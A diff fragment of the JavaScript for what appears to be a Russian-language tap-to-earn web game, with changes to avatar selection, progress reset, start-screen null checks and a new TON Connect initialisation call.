+        avatarGrid.querySelectorAll('.av-item').forEach(a => a.classList.remove('active'));
+        item.classList.add('active');
+        const val = item.dataset.av; const av = $('userAvatar');
+        if (av) { av.textContent = val; av.style.background = getComputedStyle(item).background; }
+        toast('Аватарка обновлена'); sfx.click(); haptic('light');
+      });
+    }
+    if ($('resetAll')) $('resetAll').onclick = () => {
       ['rw_points','rw_stars','rw_refs','rw_level','rw_xp','rw_pertap','rw_energy','rw_maxenergy','rw_autom',
        'rw_autotemp','rw_autotempr','rw_demo','rw_wallet','rw_upg','rw_dailycombo','rw_dailycipher',
        'rw_streak','rw_lastcheckin','rich_last_free','rw_started'
@@ -1320,12 +1355,12 @@
       toast('Прогресс сброшен'); sfx.coin();
     };
 
-    /* СТАРТ */
+    /* ===== СТАРТ ===== */
     (function initStart(){
       const seen = localStorage.getItem('rw_started') === '1';
-      const ss = $('startScreen'); if (seen) ss.classList.add('hide');
-      $('startBtn').onclick = () => {
-        localStorage.setItem('rw_started', '1'); ss.classList.add('hide');
+      const ss = $('startScreen'); if (seen && ss) ss.classList.add('hide');
+      if ($('startBtn')) $('startBtn').onclick = () => {
+        localStorage.setItem('rw_started', '1'); if (ss) ss.classList.add('hide');
         ensureAudio();
         if (musicOn) startWinterMusic();
         toast('Погнали! ❄️'); sfx.coin();
@@ -1333,6 +1368,8 @@
     })();
 
     renderUpgrades(); saveAll();
+    initTonConnect();
+  })();
   </script>
 </body>
 </html>
